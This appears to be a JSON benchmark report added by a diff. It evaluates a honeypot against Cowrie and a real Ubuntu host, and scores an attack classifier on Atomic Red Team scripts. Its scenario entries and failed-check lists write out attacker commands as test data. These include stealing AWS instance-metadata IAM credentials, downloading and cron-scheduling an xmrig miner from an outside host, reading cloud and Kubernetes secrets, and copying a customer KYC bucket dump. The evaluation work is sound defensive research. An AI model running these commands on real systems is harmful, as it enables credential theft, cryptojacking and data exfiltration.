@@ -1,0 +1,749 @@
+{
+ "made": "2026-12-25",
+ "version": "3.0.0",
+ "machine": {
+  "processor": "12th Gen Intel(R) Core(TM) i7-12700H",
+  "python": "3.15.3",
+  "system": "Windows 11"
+ },
+ "static": {
+  "consistency": {
+   "passed": 1,
+   "total": 49,
+   "failed": [
+    "write-read",
+    "size",
+    "mode",
+    "umask",
+    "stat",
+    "directory",
+    "delete",
+    "move",
+    "symlink",
+    "archive",
+    "checksum",
+    "base64",
+    "sed",
+    "pipeline",
+    "awk",
+    "arithmetic",
+    "loop",
+    "condition",
+    "function",
+    "status",
+    "redirect",
+    "variable",
+    "expansion",
+    "environment",
+    "heredoc",
+    "script",
+    "not-executable",
+    "find",
+    "grep",
+    "identity",
+    "host-name",
+    "cpu",
+    "memory",
+    "kernel",
+    "uptime",
+    "clock",
+    "file-time",
+    "background",
+    "kill",
+    "own-process",
+    "crontab",
+    "new-user",
+    "sudo",
+    "history",
+    "disk",
+    "python",
+    "download",
+    "firewall"
+   ]
+  },
+  "replay": {
+   "campaigns": {
+    "alpha": {
+     "depth": 3,
+     "steps": 14,
+     "stopped_at": "ps -ef"
+    },
+    "bravo": {
+     "depth": 2,
+     "steps": 15,
+     "stopped_at": "ip a"
+    },
+    "charlie": {
+     "depth": 2,
+     "steps": 19,
+     "stopped_at": "ls -la ~"
+    },
+    "delta": {
+     "depth": 0,
+     "steps": 14,
+     "stopped_at": "cat /proc/1/cgroup"
+    },
+    "echo": {
+     "depth": 1,
+     "steps": 14,
+     "stopped_at": "uname -m"
+    },
+    "foxtrot": {
+     "depth": 5,
+     "steps": 20,
+     "stopped_at": "cat /tmp/fp_check.txt"
+    }
+   },
+   "steps_passed": 13,
+   "steps_total": 96,
+   "mean_depth": 2.2,
+   "completed": 0
+  }
+ },
+ "in_process": {
+  "consistency": {
+   "passed": 52,
+   "total": 52,
+   "failed": []
+  },
+  "replay": {
+   "campaigns": {
+    "alpha": {
+     "depth": 14,
+     "steps": 14,
+     "stopped_at": ""
+    },
+    "bravo": {
+     "depth": 15,
+     "steps": 15,
+     "stopped_at": ""
+    },
+    "charlie": {
+     "depth": 19,
+     "steps": 19,
+     "stopped_at": ""
+    },
+    "delta": {
+     "depth": 14,
+     "steps": 14,
+     "stopped_at": ""
+    },
+    "echo": {
+     "depth": 14,
+     "steps": 14,
+     "stopped_at": ""
+    },
+    "foxtrot": {
+     "depth": 20,
+     "steps": 20,
+     "stopped_at": ""
+    }
+   },
+   "steps_passed": 96,
+   "steps_total": 96,
+   "mean_depth": 16,
+   "completed": 6
+  }
+ },
+ "engine": {
+  "unit": "ms",
+  "commands": 102,
+  "rounds": 20,
+  "shell": {
+   "samples": 2040,
+   "p50": 0.129,
+   "p95": 0.474,
+   "p99": 1.633,
+   "max": 5.049
+  },
+  "classifier": {
+   "samples": 2040,
+   "p50": 0.128,
+   "p95": 0.678,
+   "p99": 1.268,
+   "max": 2.772
+  },
+  "rules": {
+   "samples": 2040,
+   "p50": 0.027,
+   "p95": 0.072,
+   "p99": 0.132,
+   "max": 0.312
+  },
+  "rules_written": 59,
+  "commands_with_rules": 36
+ },
+ "shells": {
+  "scripts": 416,
+  "same": 416,
+  "different": []
+ },
+ "classifier": {
+  "dataset": "Atomic Red Team, Linux",
+  "commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "development": {
+   "scripts": 232,
+   "techniques": 91,
+   "technique": 95.3,
+   "parent_technique": 95.7,
+   "tactic": 97.0,
+   "first_technique": 78.0,
+   "first_tactic": 84.5,
+   "found_per_script": 2.15,
+   "ms_p50": 0.6,
+   "ms_p95": 3.42
+  },
+  "held_out": {
+   "scripts": 191,
+   "techniques": 84,
+   "technique": 74.9,
+   "parent_technique": 78.5,
+   "tactic": 82.2,
+   "first_technique": 59.7,
+   "first_tactic": 68.6,
+   "found_per_script": 2.1,
+   "ms_p50": 0.5,
+   "ms_p95": 3.39
+  },
+  "ordinary": {
+   "commands": 104,
+   "rated_high": 4,
+   "which": [
+    "sudo su -",
+    "sudo reboot",
+    "scp report.pdf backup@10.0.0.9:/srv/reports/",
+    "ssh backup@10.0.0.9"
+   ]
+  },
+  "robustness": {
+   "scripts": 423,
+   "internal_errors": 0,
+   "unfinished": 0,
+   "ms_p50": 0.36,
+   "ms_p95": 3.0,
+   "ms_max": 57.0
+  }
+ },
+ "rules": {
+  "commands": 533,
+  "commands_with_rules": 294,
+  "snort": {
+   "version": "3.9.2.0",
+   "rules": 25,
+   "accepted": true
+  },
+  "nftables": {
+   "version": "1.1.7",
+   "rules": 15,
+   "accepted": true
+  },
+  "iptables": {
+   "rules": 15,
+   "accepted": true
+  },
+  "modsecurity": {
+   "version": "2.9.5-1",
+   "rules": 30,
+   "accepted": true,
+   "attacks_refused": 4,
+   "attacks": 4,
+   "requests_passed": 2,
+   "requests": 2
+  }
+ },
+ "hosts": {
+  "chameleonshell": {
+   "consistency": {
+    "passed": 49,
+    "total": 49,
+    "failed": []
+   },
+   "cloud": {
+    "passed": 3,
+    "total": 3,
+    "failed": []
+   },
+   "replay": {
+    "campaigns": {
+     "alpha": {
+      "depth": 14,
+      "steps": 14,
+      "stopped_at": ""
+     },
+     "bravo": {
+      "depth": 15,
+      "steps": 15,
+      "stopped_at": ""
+     },
+     "charlie": {
+      "depth": 19,
+      "steps": 19,
+      "stopped_at": ""
+     },
+     "delta": {
+      "depth": 14,
+      "steps": 14,
+      "stopped_at": ""
+     },
+     "echo": {
+      "depth": 14,
+      "steps": 14,
+      "stopped_at": ""
+     },
+     "foxtrot": {
+      "depth": 20,
+      "steps": 20,
+      "stopped_at": ""
+     }
+    },
+    "steps_passed": 96,
+    "steps_total": 96,
+    "mean_depth": 16,
+    "completed": 6
+   },
+   "round_trip": {
+    "unit": "ms",
+    "commands": [
+     "pwd",
+     "whoami",
+     "id",
+     "uname -a",
+     "ls -la /",
+     "cat /etc/passwd"
+    ],
+    "samples": 240,
+    "p50": 1.748,
+    "p95": 2.486,
+    "p99": 2.825,
+    "max": 3.007
+   },
+   "scenarios": {
+    "recon": [
+     {
+      "command": "whoami; id; uname -r",
+      "output": "ubuntu\nuid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),118(lxd),122(docker)\n6.8.0-1015-aws",
+      "ok": true,
+      "ms": 2.29
+     },
+     {
+      "command": "find / -perm -4000 2>/dev/null | sort | tail -3",
+      "output": "/usr/bin/umount\n/usr/lib/dbus-1.0/dbus-daemon-launch-helper\n/usr/lib/openssh/ssh-keysign",
+      "ok": true,
+      "ms": 5.57
+     },
+     {
+      "command": "umask 077; echo beacon=on > /tmp/.payload; ls -l /tmp/.payload",
+      "output": "-rw------- 1 ubuntu ubuntu 10 Dec 25 18:12 /tmp/.payload",
+      "ok": true,
+      "ms": 2.49
+     },
+     {
+      "command": "cat /tmp/.payload; sha256sum /tmp/.payload | cut -c1-12",
+      "output": "beacon=on\n03c8a7c118b6",
+      "ok": true,
+      "ms": 2.45
+     }
+    ],
+    "metadata": [
+     {
+      "command": "TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'); echo ${#TOKEN}",
+      "output": "56",
+      "ok": true,
+      "ms": 3.4
+     },
+     {
+      "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "output": "prod-eks-worker-nodes-role",
+      "ok": true,
+      "ms": 2.89
+     },
+     {
+      "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role | head -4",
+      "output": "{\n  \"Code\": \"Success\",\n  \"LastUpdated\": \"2026-12-25T17:45:00Z\",\n  \"Type\": \"AWS-HMAC\",",
+      "ok": true,
+      "ms": 3.29
+     }
+    ],
+    "miner": [
+     {
+      "command": "wget -q http://203.0.113.4/bins/xmrig -O /tmp/xmrig; chmod 755 /tmp/xmrig; ls -l /tmp/xmrig",
+      "output": "-rwxr-xr-x 1 ubuntu ubuntu 3756902 Dec 25 18:12 /tmp/xmrig",
+      "ok": true,
+      "ms": 411.34
+     },
+     {
+      "command": "echo '*/5 * * * * /tmp/xmrig' | crontab -; crontab -l",
+      "output": "*/5 * * * * /tmp/xmrig",
+      "ok": true,
+      "ms": 2.83
+     },
+     {
+      "command": "nohup sleep 600 > /dev/null 2>&1 &",
+      "output": "[1] 14577",
+      "ok": true,
+      "ms": 2.31
+     },
+     {
+      "command": "ps aux | grep '[s]leep 600'",
+      "output": "ubuntu     14577  0.0  0.0   9216  3584 pts/0    S    18:12   0:00 sleep 600",
+      "ok": true,
+      "ms": 3.09
+     }
+    ],
+    "clock": [
+     {
+      "command": "cat /proc/uptime; sleep 2; cat /proc/uptime",
+      "output": "367241.53 2871828.75\n367243.53 2871844.39",
+      "ok": true,
+      "ms": 2003.4
+     },
+     {
+      "command": "date +%s; sleep 1; date +%s",
+      "output": "1798222360\n1798222361",
+      "ok": true,
+      "ms": 1004.55
+     },
+     {
+      "command": "nproc; grep -c ^processor /proc/cpuinfo",
+      "output": "8\n8",
+      "ok": true,
+      "ms": 2.68
+     },
+     {
+      "command": "uname -r; cut -d' ' -f3 /proc/version",
+      "output": "6.8.0-1015-aws\n6.8.0-1015-aws",
+      "ok": true,
+      "ms": 2.29
+     }
+    ]
+   }
+  },
+  "cowrie": {
+   "consistency": {
+    "passed": 34,
+    "total": 49,
+    "failed": [
+     "umask",
+     "stat",
+     "symlink",
+     "archive",
+     "checksum",
+     "expansion",
+     "grep",
+     "background",
+     "kill",
+     "own-process",
+     "crontab",
+     "new-user",
+     "disk",
+     "python",
+     "firewall"
+    ]
+   },
+   "version": "3.1.13",
+   "replay": {
+    "campaigns": {
+     "alpha": {
+      "depth": 10,
+      "steps": 14,
+      "stopped_at": "crontab -l"
+     },
+     "bravo": {
+      "depth": 2,
+      "steps": 15,
+      "stopped_at": "ip a"
+     },
+     "charlie": {
+      "depth": 5,
+      "steps": 19,
+      "stopped_at": "netstat -tuln"
+     },
+     "delta": {
+      "depth": 0,
+      "steps": 14,
+      "stopped_at": "cat /proc/1/cgroup"
+     },
+     "echo": {
+      "depth": 5,
+      "steps": 14,
+      "stopped_at": "[ /tmp/.payload_fake_mtime -nt /bin/ls ] || [ /tmp/.payload_fake_mtime -ot /bin/ls ] || echo same"
+     },
+     "foxtrot": {
+      "depth": 11,
+      "steps": 20,
+      "stopped_at": "TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-token-ttl-seconds: 60') && curl "
+     }
+    },
+    "steps_passed": 33,
+    "steps_total": 96,
+    "mean_depth": 5.5,
+    "completed": 0
+   },
+   "round_trip": {
+    "unit": "ms",
+    "commands": [
+     "pwd",
+     "whoami",
+     "id",
+     "uname -a",
+     "ls -la /",
+     "cat /etc/passwd"
+    ],
+    "samples": 240,
+    "p50": 1.478,
+    "p95": 3.677,
+    "p99": 3.852,
+    "max": 3.965
+   },
+   "scenarios": {
+    "recon": [
+     {
+      "command": "whoami; id; uname -r",
+      "output": "root\nuid=0(root) gid=0(root) groups=0(root)\n6.1.0-21-amd64",
+      "ok": true,
+      "ms": 2.54
+     },
+     {
+      "command": "find / -perm -4000 2>/dev/null | sort | tail -3",
+      "output": "",
+      "ok": false,
+      "ms": 3.39
+     },
+     {
+      "command": "umask 077; echo beacon=on > /tmp/.payload; ls -l /tmp/.payload",
+      "output": "-rw-r--r-- 1 root root 10 2026-12-25 18:13 /tmp/.payload",
+      "ok": false,
+      "ms": 124.06
+     },
+     {
+      "command": "cat /tmp/.payload; sha256sum /tmp/.payload | cut -c1-12",
+      "output": "beacon=on",
+      "ok": false,
+      "ms": 4.81
+     }
+    ],
+    "metadata": [
+     {
+      "command": "TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'); echo ${#TOKEN}",
+      "output": "curl: option -X not recognized\ncurl: try 'curl --help' or 'curl --manual' for more information\n0",
+      "ok": false,
+      "ms": 4.91
+     },
+     {
+      "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "output": "curl: option -H not recognized\ncurl: try 'curl --help' or 'curl --manual' for more information",
+      "ok": false,
+      "ms": 4.97
+     },
+     {
+      "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role | head -4",
+      "output": "curl: option -H not recognized\ncurl: try 'curl --help' or 'curl --manual' for more information",
+      "ok": false,
+      "ms": 5.35
+     }
+    ],
+    "miner": [
+     {
+      "command": "wget -q http://203.0.113.4/bins/xmrig -O /tmp/xmrig; chmod 755 /tmp/xmrig; ls -l /tmp/xmrig",
+      "output": "-rwxr-xr-x 1 root root 52 2026-12-25 18:13 /tmp/xmrig",
+      "ok": true,
+      "ms": 68.36
+     },
+     {
+      "command": "echo '*/5 * * * * /tmp/xmrig' | crontab -; crontab -l",
+      "output": "no crontab for root",
+      "ok": false,
+      "ms": 3.3
+     },
+     {
+      "command": "nohup sleep 600 > /dev/null 2>&1 &",
+      "output": "[1] 28486\n(no prompt after 15 seconds)",
+      "ok": false,
+      "ms": 15013.14
+     },
+     {
+      "command": "ps aux | grep '[s]leep 600'",
+      "output": "",
+      "ok": false,
+      "ms": 3.89
+     }
+    ],
+    "clock": [
+     {
+      "command": "cat /proc/uptime; sleep 2; cat /proc/uptime",
+      "output": "4288469.47 8319630.76\n4288471.47 8319634.65",
+      "ok": true,
+      "ms": 2004.81
+     },
+     {
+      "command": "date +%s; sleep 1; date +%s",
+      "output": "1798222445\n1798222446",
+      "ok": true,
+      "ms": 1003.69
+     },
+     {
+      "command": "nproc; grep -c ^processor /proc/cpuinfo",
+      "output": "2\n2",
+      "ok": true,
+      "ms": 3.46
+     },
+     {
+      "command": "uname -r; cut -d' ' -f3 /proc/version",
+      "output": "6.1.0-21-amd64\n6.1.0-21-amd64",
+      "ok": true,
+      "ms": 2.71
+     }
+    ]
+   }
+  },
+  "ubuntu": {
+   "consistency": {
+    "passed": 49,
+    "total": 49,
+    "failed": []
+   },
+   "campaign_checks": {
+    "passed": 76,
+    "total": 96,
+    "failed": [
+     "bravo: curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/",
+     "bravo: curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/",
+     "bravo: curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/",
+     "bravo: cat /home/ubuntu/.aws/credentials",
+     "bravo: cat /var/www/html/.env",
+     "bravo: aws sts get-caller-identity",
+     "bravo: aws s3 ls",
+     "bravo: aws s3 cp s3://customer-kyc-documents-vault/dump_2026_11.tar.gz ./dump_2026_11.tar.gz",
+     "delta: ls -la /var/run/secrets/kubernetes.io/serviceaccount/",
+     "delta: cat /var/run/secrets/kubernetes.io/serviceaccount/token",
+     "delta: export KUBE_TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)",
+     "delta: kubectl get pods -A",
+     "delta: kubectl get secrets",
+     "delta: kubectl describe secret rds-db-credentials",
+     "delta: ls -la /var/run/docker.sock",
+     "delta: docker ps -a",
+     "delta: docker images",
+     "delta: cat /home/ubuntu/deploy_k8s.sh",
+     "delta: curl -sk -H \"Authorization: Bearer $KUBE_TOKEN\" https://kubernetes.default.svc/api/v1/name",
+     "foxtrot: TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-to"
+    ]
+   },
+   "round_trip": {
+    "unit": "ms",
+    "commands": [
+     "pwd",
+     "whoami",
+     "id",
+     "uname -a",
+     "ls -la /",
+     "cat /etc/passwd"
+    ],
+    "samples": 240,
+    "p50": 1.245,
+    "p95": 1.778,
+    "p99": 1.892,
+    "max": 2.089
+   },
+   "scenarios": {
+    "recon": [
+     {
+      "command": "whoami; id; uname -r",
+      "output": "ubuntu\nuid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),27(sudo)\n6.18.58.1-microsoft-standard-WSL2",
+      "ok": true,
+      "ms": 3.56
+     },
+     {
+      "command": "find / -perm -4000 2>/dev/null | sort | tail -3",
+      "output": "/usr/bin/sudo\n/usr/bin/umount\n/usr/lib/openssh/ssh-keysign",
+      "ok": true,
+      "ms": 69.26
+     },
+     {
+      "command": "umask 077; echo beacon=on > /tmp/.payload; ls -l /tmp/.payload",
+      "output": "-rw------- 1 ubuntu ubuntu 10 Dec 25 18:14 /tmp/.payload",
+      "ok": true,
+      "ms": 1.79
+     },
+     {
+      "command": "cat /tmp/.payload; sha256sum /tmp/.payload | cut -c1-12",
+      "output": "beacon=on\n03c8a7c118b6",
+      "ok": true,
+      "ms": 1.91
+     }
+    ],
+    "metadata": [
+     {
+      "command": "TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'); echo ${#TOKEN}",
+      "output": "0",
+      "ok": false,
+      "ms": 6.24
+     },
+     {
+      "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "output": "",
+      "ok": false,
+      "ms": 5.51
+     },
+     {
+      "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role | head -4",
+      "output": "",
+      "ok": false,
+      "ms": 5.43
+     }
+    ],
+    "miner": [
+     {
+      "command": "wget -q http://203.0.113.4/bins/xmrig -O /tmp/xmrig; chmod 755 /tmp/xmrig; ls -l /tmp/xmrig",
+      "output": "-rwxr-xr-x 1 ubuntu ubuntu 52 Dec 25 14:02 /tmp/xmrig",
+      "ok": true,
+      "ms": 4.43
+     },
+     {
+      "command": "echo '*/5 * * * * /tmp/xmrig' | crontab -; crontab -l",
+      "output": "*/5 * * * * /tmp/xmrig",
+      "ok": true,
+      "ms": 6.33
+     },
+     {
+      "command": "nohup sleep 600 > /dev/null 2>&1 &",
+      "output": "[1] 1701",
+      "ok": true,
+      "ms": 1.24
+     },
+     {
+      "command": "ps aux | grep '[s]leep 600'",
+      "output": "ubuntu      1701  0.0  0.0   2800  1648 pts/0    S    18:14   0:00 sleep 600",
+      "ok": true,
+      "ms": 2.2
+     }
+    ],
+    "clock": [
+     {
+      "command": "cat /proc/uptime; sleep 2; cat /proc/uptime",
+      "output": "457.64 2484.29\n459.64 2495.28",
+      "ok": true,
+      "ms": 2003.33
+     },
+     {
+      "command": "date +%s; sleep 1; date +%s",
+      "output": "1798222475\n1798222476",
+      "ok": true,
+      "ms": 1003.03
+     },
+     {
+      "command": "nproc; grep -c ^processor /proc/cpuinfo",
+      "output": "6\n6",
+      "ok": true,
+      "ms": 2.21
+     },
+     {
+      "command": "uname -r; cut -d' ' -f3 /proc/version",
+      "output": "6.18.58.1-microsoft-standard-WSL2\n6.18.58.1-microsoft-standard-WSL2",
+      "ok": true,
+      "ms": 1.74
+     }
+    ]
+   }
+  }
+ }
+}
